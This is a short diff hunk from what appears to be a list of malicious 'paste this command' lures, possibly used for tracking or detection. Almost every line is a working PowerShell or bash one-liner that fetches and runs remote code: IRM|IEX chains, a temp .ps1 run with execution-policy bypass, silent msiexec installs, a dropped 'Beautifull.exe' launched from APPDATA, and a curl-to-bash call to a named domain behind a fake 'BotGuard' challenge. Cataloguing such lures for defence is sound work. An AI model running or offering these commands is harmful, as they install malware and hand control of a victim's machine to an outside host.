@@ -8,8 +8,8 @@ $tok='<TOKEN>';$id='<HEX_ID>';$interval=420; function _ea_inv($cfg){ $r=array('t
 powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"
 IRM <URL> | IEX
 cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit
-$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit
 IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX
+$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit
 $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit
 (irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9g4ne06u.hurricanewoodwork.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
